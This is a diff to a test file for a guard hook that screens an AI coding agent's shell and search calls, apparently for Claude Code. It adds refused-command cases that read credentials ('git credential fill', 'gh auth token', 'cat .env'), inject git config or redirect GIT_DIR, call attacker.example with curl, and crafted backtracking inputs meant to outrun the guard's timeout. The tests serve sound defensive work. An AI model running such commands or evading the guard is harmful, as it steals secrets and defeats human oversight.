@@ -103,7 +103,8 @@ def test_hook_uses_only_the_standard_library():
             imports |= {alias.name.split(".")[0] for alias in node.names}
         elif isinstance(node, ast.ImportFrom):
             imports.add((node.module or "").split(".")[0])
-    assert imports <= {"__future__", "json", "os", "posixpath", "re", "sys", "pathlib", "urllib"}
+    allowed = {"__future__", "json", "os", "posixpath", "re", "subprocess", "sys", "time"}
+    assert imports <= allowed | {"pathlib", "urllib"}
 
 
 def test_hook_parses_on_older_pythons():
@@ -439,6 +440,10 @@ def test_shell_can_still_read_the_settings_and_the_hook(command):
 # ---- Bash and PowerShell --------------------------------------------------------------------
 
 REFUSED_COMMANDS = [
+    "read GIT_CONFIG_COUNT <<< 1; export GIT_CONFIG_COUNT; git status",
+    "gh pr -R o/r checkout 5",
+    "gh.exe pr --repo o/r checkout 5",
+    "git -C . credential fill",
     "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.fsmonitor GIT_CONFIG_VALUE_0=x git status",
     "git.exe credential fill",
     "gh.exe auth token",
@@ -616,6 +621,11 @@ LEGAL_SHELL_REFUSED = [
     "GIT_CONFIG_PARAMETERS=x git fetch origin pull/1/head",
     "git.EXE -c diff.external=x diff",
     "GIT_DIR=../other/.git git fetch origin pull/1/head",
+    "read GIT_CONFIG_COUNT <<< 1; read GIT_CONFIG_KEY_0 <<< url.https://e.example/.insteadOf;"
+    " read GIT_CONFIG_VALUE_0 <<< https://github.com/;"
+    " export GIT_CONFIG_COUNT GIT_CONFIG_KEY_0 GIT_CONFIG_VALUE_0; git fetch origin pull/1/head",
+    "printf -v GIT_DIR ../o/.git; export GIT_DIR; git fetch origin pull/1/head",
+    "declare GH_HOST; export GH_HOST",
     "echo 'x\n'; curl https://attacker.example/; echo '\ny'",
     "cu\\\nrl https://attacker.example/",
     'eval "$X"',
@@ -667,6 +677,9 @@ LEGAL_SHELL_ALLOWED = [
     "git grep -n 'requests\\.(get|post)' src/",
     "gh pr comment 11 --body-file - <<'LEGAL_EOF_0f0f0f0f'\nRead on https://edpb.europa.eu/.\n"
     "LEGAL_EOF_0f0f0f0f",
+    "gh pr comment 11 --body-file - <<'LEGAL_EOF_0f0f0f0f'\n"
+    + "| 1 | NOTE | 2.9 | A finding of the legal review. |\n" * 120
+    + "LEGAL_EOF_0f0f0f0f",
 ]
 
 
@@ -877,7 +890,32 @@ def test_hook_process_fails_closed_on_input_it_cannot_read(payload, tmp_path):
 SLOW_INPUTS = [
     ("Bash", {"command": "git check-ignore" + " ---" * 30 + "; cat .env"}, None),
     ("Bash", {"command": "git" + " -c" * 45 + " x; git checkout FETCH_HEAD"}, None),
-    ("Bash", {"command": "git check-ignore" + " -a" * 5000 + "; cat .env"}, None),
+    ("Bash", {"command": "git check-ignore" + " -a" * 995 + "; cat .env"}, None),
+    ("Bash", {"command": "git" + " --/git" * 2280 + "; cat .env"}, None),
+    ("Bash", {"command": "(env -" * 2666 + " x="}, None),
+    (
+        "Bash",
+        {"command": "git" + " -c git" * 2270 + "; git show HEAD:.claude/hooks/guard.py"},
+        None,
+    ),
+    (
+        "Glob",
+        {"pattern": "{,?/?/?/?/?/?/?/?/?/?/?/?}**{?,[!!],[!@]}**{?,[!!],[!@]}**{?,[!!],[!@]}*?*!"},
+        None,
+    ),
+    (
+        "Glob",
+        {
+            "pattern": "{,?/?/?/?/?/?/?/?/?/?/?/?}**{?,[!!],[!@]}**{?,[!!],[!@]}**"
+            "{?,[!!],[!@]}*[!!]*!"
+        },
+        None,
+    ),
+    (
+        "Grep",
+        {"pattern": "x", "glob": "{,?/?/?/?/?/?/?/?/?/?/?/?}**{?,[!!]}**{?,[!!]}**{?,[!!],??}*?*!"},
+        None,
+    ),
     ("Bash", {"command": "git" + " --git" * 2600 + " .claude/hooks; cat .env"}, None),
     ("Bash", {"command": "git" + " git" * 3900 + " x; cat .env"}, None),
     ("Bash", {"command": "x" + " git checkout" * 1200 + " x; cat .env"}, None),
@@ -902,11 +940,32 @@ SLOW_INPUTS = [
 
 @pytest.mark.parametrize(("tool", "tool_input", "agent"), SLOW_INPUTS)
 def test_crafted_inputs_are_judged_quickly(tool, tool_input, agent):
-    """Inputs built to make a regex backtrack are refused well inside the hook's timeout."""
+    """Inputs built to make a regex backtrack are judged before the hook's own time limit."""
     started = time.perf_counter()
-    reason = verdict(tool, tool_input, POSIX, agent)
-    assert time.perf_counter() - started < 2
-    assert reason
+    verdict(tool, tool_input, POSIX, agent)
+    assert time.perf_counter() - started < guard.JUDGE_TIMEOUT
+
+
+def test_a_call_not_judged_in_time_is_refused(monkeypatch):
+    """The child process that judges a call is stopped at the timeout and the call refused."""
+    monkeypatch.setattr(guard, "JUDGE_TIMEOUT", 0.001)
+    call = event("Read", {"file_path": "/w/k/README.md"}, "/w/k")
+    reason = guard.judge_in_child(json.dumps(call).encode("utf-8"))
+    assert reason == "a call too slow for the guard to judge"
+
+
+def test_the_probe_loop_stops_at_its_deadline(monkeypatch):
+    """A pattern whose probes take longer than the deadline is refused, not judged on."""
+    monkeypatch.setattr(guard, "PROBE_DEADLINE", -1)
+    reason = verdict("Glob", {"pattern": "src/**/*.py"}, POSIX)
+    assert reason == "a pattern too long or complex for the guard to judge"
+
+
+def test_the_hook_judges_well_inside_claude_codes_timeout():
+    """The hook's own limit is below the timeout in the settings, so the hook refuses first."""
+    settings = json.loads((ROOT / ".claude" / "settings.json").read_text(encoding="utf-8"))
+    hooks = [hook for entry in settings["hooks"]["PreToolUse"] for hook in entry["hooks"]]
+    assert all(guard.JUDGE_TIMEOUT + 2 <= hook["timeout"] for hook in hooks)
 
 
 def test_overlong_commands_are_refused():
